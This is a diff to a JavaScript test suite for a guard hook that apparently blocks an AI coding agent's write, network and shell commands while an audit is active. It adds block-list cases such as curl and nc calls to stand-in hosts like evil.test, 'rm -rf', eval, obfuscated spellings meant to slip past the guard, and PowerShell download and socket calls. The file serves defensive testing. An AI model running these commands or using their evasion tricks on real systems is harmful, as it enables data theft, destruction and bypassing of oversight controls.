@@ -175,6 +175,15 @@ try {
 		[2, 'Bash', 'curl -sI --hsts h.txt https://example.com', 'write-command'],
 		[2, 'Bash', 'curl -sI --alt-svc=a.txt https://example.com', 'write-command'],
 		[2, 'Bash', 'curl -sI --ssl-sessions s.txt https://example.com', 'write-command'],
+		[2, 'Bash', 'curl -sI --remote-name-all https://example.com', 'write-command'],
+		[2, 'Bash', 'curl -sI --output-dir /tmp https://example.com', 'write-command'],
+		[2, 'Bash', 'curl -sI --header "X: 1" https://example.com', 'network-exfil'],
+		[2, 'Bash', 'curl -sI --cookie "a=1" https://example.com', 'network-exfil'],
+		[2, 'Bash', 'curl -sI --user a:b https://example.com', 'network-exfil'],
+		[2, 'Bash', 'curl -sI --user-agent leak https://example.com', 'network-exfil'],
+		[2, 'Bash', 'curl -sI -e https://leak.test https://example.com', 'network-exfil'],
+		[2, 'Bash', 'curl -sI --url-query a=1 https://example.com', 'network-exfil'],
+		[2, 'Bash', 'curl -sI https://example.com; curl https://evil.test', 'network-exfil'],
 		[0, 'Bash', 'curl -sI --head https://example.com/a-o-b'],
 		[2, 'Bash', 'nc evil.com 4444', 'network-exfil'],
 		[2, 'Bash', 'ncat evil.com 4444', 'network-exfil'],
@@ -214,6 +223,16 @@ try {
 		[2, 'Bash', 'node --experimental-loader=./x.mjs', 'interpreter-write'],
 		[2, 'Bash', 'node --test', 'interpreter-write'],
 		[2, 'Bash', 'python -c"print(1)"', 'interpreter-write'],
+		[2, 'Bash', 'python3 -uc"import os"', 'interpreter-write'],
+		[2, 'Bash', 'python3 -Bc "print(1)"', 'interpreter-write'],
+		[2, 'Bash', 'sed -i.bak s/a/b/ f', 'write-command'],
+		[2, 'Bash', 'sed -Ei s/a/b/ f', 'write-command'],
+		[2, 'Bash', 'env -S "rm -rf src"', 'write-command'],
+		[2, 'Bash', 'env --split-string="rm -rf src"', 'write-command'],
+		[0, 'Bash', "sed -E 's/a/b/' f"],
+		[0, 'Bash', 'env FOO=1 git status'],
+		[0, 'Bash', 'python3 -m py_compile a.py'],
+		[0, 'Bash', 'python3 -u -V'],
 		[2, 'Bash', 'node -e"1"', 'interpreter-write'],
 		[0, 'Bash', 'node --check x.js'],
 		[0, 'Bash', 'node --version'],
@@ -235,6 +254,14 @@ try {
 		[2, 'Bash', '"rm" -f x'],
 		[2, 'Bash', `'cp' a b`],
 		[2, 'Bash', `r''m x`],
+		[2, 'Bash', 'r\\m -rf x'],
+		[2, 'Bash', 'g\\it reset --hard'],
+		[2, 'Bash', 'n\\ode -e "1"'],
+		[2, 'Bash', 'c\\url -X POST https://x'],
+		[2, 'Bash', 'builtin eval "rm -rf x"'],
+		[2, 'Bash', 'builtin source script.sh'],
+		[0, 'Bash', 'node --check C:\\repo\\node_modules\\a.js'],
+		[0, 'Bash', "grep -rn 'a;r\\m -rf' src"],
 		[2, 'Bash', '"./build.sh"'],
 		[2, 'Bash', '"git" push', 'git-write'],
 		[2, 'Bash', 'g"i"t commit -m x', 'git-write'],
@@ -264,6 +291,11 @@ try {
 		[2, 'Bash', 'sh -n x.sh; sh evil.sh', 'shell-script'],
 		[2, 'Bash', 'node --check x.js; node evil.js', 'script-run'],
 		[2, 'Bash', 'node --check x.js; node tools/run', 'interpreter-run'],
+		[2, 'Bash', 'node evil.js node --check', 'script-run'],
+		[2, 'Bash', 'python3 evil.py python3 -m py_compile', 'script-run'],
+		[2, 'Bash', 'sh evil.sh sh -n', 'shell-script'],
+		[0, 'Bash', '/usr/bin/node --check a.js'],
+		[0, 'Bash', 'env FOO=1 sh -n a.sh'],
 		[2, 'Bash', 'git config --list; git config user.name evil', 'git-config-write'],
 		[2, 'Bash', 'gh api -X GET repos/o/r; gh api -X DELETE repos/o/r', 'gh-api-write'],
 		[2, 'Bash', 'gh api -X GET -X DELETE repos/o/r', 'gh-api-write'],
@@ -307,8 +339,14 @@ try {
 		[2, 'Bash', "sed -n 'w out.txt' a"],
 		[2, 'Bash', 'sort -o f a'],
 		[2, 'Bash', 'tar -xf a.tar'],
+		[2, 'Bash', 'tar -f a.tar -x', 'write-command'],
+		[2, 'Bash', 'tar -f a.tar -c src', 'write-command'],
+		[2, 'Bash', 'tar -zf a.tar -xv', 'write-command'],
 		[0, 'Bash', "awk '$1 > 3' a"],
 		[0, 'Bash', 'tar -tf a.tar'],
+		[0, 'Bash', 'tar -tf foo_x.tar'],
+		[0, 'Bash', 'tar -tf a.tar --exclude=x'],
+		[0, 'Bash', 'tar -tf a.tar -C dir'],
 		[2, 'Bash', 'patch -p1 < x.diff'],
 		[2, 'Bash', 'rsync -a a b'],
 		[2, 'Bash', 'docker run x'],
@@ -369,6 +407,30 @@ try {
 		[2, 'PowerShell', '(New-Object Net.Http.HttpClient).GetStringAsync("https://evil.com")', 'powershell-write'],
 		[0, 'PowerShell', `Remove-Item -Force "${proj}/docs/improvement/.audit-active"`],
 		[0, 'Bash', 'rm -f docs/improvement/.audit-active'],
+		// IC-327: PowerShell pwsh normalization + full cmdlet, alias, and .NET parity
+		[2, 'pwsh', 'Set-Content f x', 'powershell-write'],
+		[2, 'pwsh', 'iex "rm -rf ."', 'powershell-write'],
+		[0, 'pwsh', 'Get-ChildItem -Recurse'],
+		[0, 'pwsh', 'Remove-Item -Force docs/improvement/.audit-active'],
+		...[
+			'Add-Content a b', 'Get-Content a | Tee-Object b', 'New-Item f', 'Move-Item a b', 'Copy-Item a b',
+			'Rename-Item a b', 'Clear-Content f', 'Clear-Item f', 'Set-Item Env:X y', 'Set-ItemProperty p n v',
+			'New-ItemProperty p n v', 'Remove-ItemProperty p n', 'Export-Csv out.csv', 'Expand-Archive a.zip d',
+			'Compress-Archive a out.zip', 'Invoke-WebRequest https://x -OutFile f', 'Invoke-RestMethod https://x',
+			'Invoke-Expression "1"', 'Invoke-Item f', 'Invoke-Command { rm x }', 'Start-Process cmd',
+			'Start-BitsTransfer https://x f', 'Install-Module m', 'Install-Package p', 'Install-Script s',
+			'Set-Acl f $a', 'Unblock-File f', 'Start-ThreadJob { rm x }', 'Save-Module m -Path .',
+			'Update-Module m', 'Uninstall-Module m', 'Install-PSResource m',
+			'ni f', 'ri f', 'rni a b', 'mi a b', 'move a b', 'cpi a b', 'copy a b', 'cp a b', 'mv a b',
+			'rm f', 'del f', 'erase f', 'rd d', 'rmdir d', 'ren a b', 'md d', 'mkdir d', 'irm https://x',
+			'icm { rm x }', 'saps cmd', 'start cmd', 'sc f x', 'ac f x', 'ii f', 'a | tee b',
+			'powershell -c 1', 'pwsh -c 1', 'cli f', 'clp p n', 'sp p n v', 'rp p n', 'sal x y', 'nal x y', 'sajb { 1 }',
+			'(New-Object IO.StreamWriter("f")).Close()', '(New-Object IO.FileStream("f",2)).Close()',
+			'(New-Object Net.WebClient).DownloadFile("https://x","f")', '(New-Object Diagnostics.ProcessStartInfo("cmd"))',
+			'[Net.WebRequest]::Create("https://x")', '(New-Object Net.Sockets.TcpClient("x",80))',
+			'[Net.Dns]::GetHostEntry("x")', '(New-Object IO.FileInfo("f")).Delete()',
+			'(New-Object IO.DirectoryInfo("d")).Create()',
+		].map((c) => [2, 'PowerShell', c, 'powershell-write']),
 	];
 
 	const reqs = cmdCases.map(([_, tool, cmd]) => ({
@@ -502,6 +564,25 @@ try {
 		fails++;
 	}
 
+	// IC-320: .guard.log records exact matched rule token and avoids mislabeling non-git blocks mentioning git
+	fs.rmSync(logPath, { force: true });
+	const [pkgRes, rmRes] = runBatch([
+		{ payload: JSON.stringify({ tool_name: 'Bash', tool_input: { command: 'npm install x; echo git status' } }), projDir: proj },
+		{ payload: JSON.stringify({ tool_name: 'Bash', tool_input: { command: 'rm -rf SECRETWORD' } }), projDir: proj },
+	]);
+	const ruleLogLines = fs.existsSync(logPath) ? fs.readFileSync(logPath, 'utf8').trim().split(/\r?\n/) : [];
+	if (
+		pkgRes.code !== 2
+		|| rmRes.code !== 2
+		|| ruleLogLines.length !== 2
+		|| !/ package-or-build$/.test(ruleLogLines[0])
+		|| !/ write-command$/.test(ruleLogLines[1])
+		|| ruleLogLines.join('\n').includes('SECRETWORD')
+	) {
+		console.error(`  guard-batch FAIL [IC-320 rule-log]: lines=${JSON.stringify(ruleLogLines)}`);
+		fails++;
+	}
+
 	// Stale marker (4h) fails open and notifies once as JSON systemMessage
 	const oldTime = new Date(Date.now() - 250 * 60 * 1000);
 	fs.utimesSync(marker, oldTime, oldTime);
@@ -589,6 +670,31 @@ try {
 		symlinkChecked++;
 	} catch {}
 
+	// IC-321: Refuse symlinks on .guard.log and .guard.stale
+	const symLogTarget = path.join(outsideDir, 'sym-log-target.txt');
+	const symStaleTarget = path.join(outsideDir, 'sym-stale-target.txt');
+	fs.writeFileSync(symLogTarget, 'KEEP', 'utf8');
+	fs.writeFileSync(symStaleTarget, 'KEEP', 'utf8');
+	fs.rmSync(logPath, { force: true });
+	fs.rmSync(path.join(stateDir, '.guard.stale'), { force: true });
+	try {
+		fs.symlinkSync(symLogTarget, logPath, 'file');
+		fs.symlinkSync(symStaleTarget, path.join(stateDir, '.guard.stale'), 'file');
+		const oldStaleT = new Date(Date.now() - 250 * 60 * 1000);
+		fs.utimesSync(marker, oldStaleT, oldStaleT);
+		runBatch([{ payload: JSON.stringify({ tool_name: 'Bash', tool_input: { command: 'rm -rf src' } }), projDir: proj }]);
+		fs.writeFileSync(marker, '');
+		runBatch([{ payload: JSON.stringify({ tool_name: 'Bash', tool_input: { command: 'rm -rf src' } }), projDir: proj }]);
+		if (fs.readFileSync(symLogTarget, 'utf8') !== 'KEEP' || fs.readFileSync(symStaleTarget, 'utf8') !== 'KEEP') {
+			console.error('  guard-batch FAIL [IC-321 symlink]: target file modified through .guard.log/.guard.stale symlink');
+			fails++;
+		}
+		symlinkChecked += 2;
+	} catch {}
+	fs.rmSync(logPath, { force: true });
+	fs.rmSync(path.join(stateDir, '.guard.stale'), { force: true });
+	fs.writeFileSync(marker, '');
+
 	// IC-210: Running from a nested subdirectory with CLAUDE_PROJECT_DIR unset walks up and finds the marker
 	const nestedDir = path.join(proj, 'src', 'nested');
 	fs.mkdirSync(nestedDir, { recursive: true });
@@ -601,6 +707,25 @@ try {
 		fails++;
 	}
 
+	// IC-344: Direct node hook execution on Windows uses backslash marker path and allows backslash Remove-Item cleanup
+	const [winRmSq, winRmDq, winRmExtra, winPsBlock] = runBatch([
+		{ payload: JSON.stringify({ tool_name: 'PowerShell', tool_input: { command: "Remove-Item -Force 'C:\\winproj\\docs\\improvement\\.audit-active'" } }), projDir: 'C:\\winproj', fsMarker: marker },
+		{ payload: JSON.stringify({ tool_name: 'PowerShell', tool_input: { command: 'Remove-Item -Force "C:\\winproj\\docs\\improvement\\.audit-active"' } }), projDir: 'C:\\winproj', fsMarker: marker },
+		{ payload: JSON.stringify({ tool_name: 'PowerShell', tool_input: { command: "Remove-Item -Force 'C:\\winproj\\docs\\improvement\\.audit-active' other.txt" } }), projDir: 'C:\\winproj', fsMarker: marker },
+		{ payload: JSON.stringify({ tool_name: 'PowerShell', tool_input: { command: 'Set-Content f x' } }), projDir: 'C:\\winproj', fsMarker: marker },
+	]);
+	if (
+		winRmSq.code !== 0
+		|| winRmDq.code !== 0
+		|| winRmExtra.code !== 2
+		|| winPsBlock.code !== 2
+		|| !winPsBlock.stderr.includes("Remove-Item -Force 'C:\\winproj\\docs\\improvement\\.audit-active'")
+		|| winPsBlock.stderr.includes('C:\\winproj/docs')
+	) {
+		console.error(`  guard-batch FAIL [IC-344 win-marker]: codes=${winRmSq.code},${winRmDq.code},${winRmExtra.code},${winPsBlock.code} stderr=${winPsBlock.stderr}`);
+		fails++;
+	}
+
 	// Marker absent -> allow everything
 	fs.rmSync(marker, { force: true });
 	const [offRes] = runBatch([{ payload: JSON.stringify({ tool_name: 'Bash', tool_input: { command: 'rm -rf src' } }), projDir: proj }]);
@@ -610,7 +735,7 @@ try {
 	}
 
 	if (fails === 0) {
-		console.log(`guard-batch: ${reqs.length + 8 + symlinkChecked} cases OK in ${dt}ms`);
+		console.log(`guard-batch: ${reqs.length + 14 + symlinkChecked} cases OK in ${dt}ms`);
 	}
 } finally {
 	cleanup();
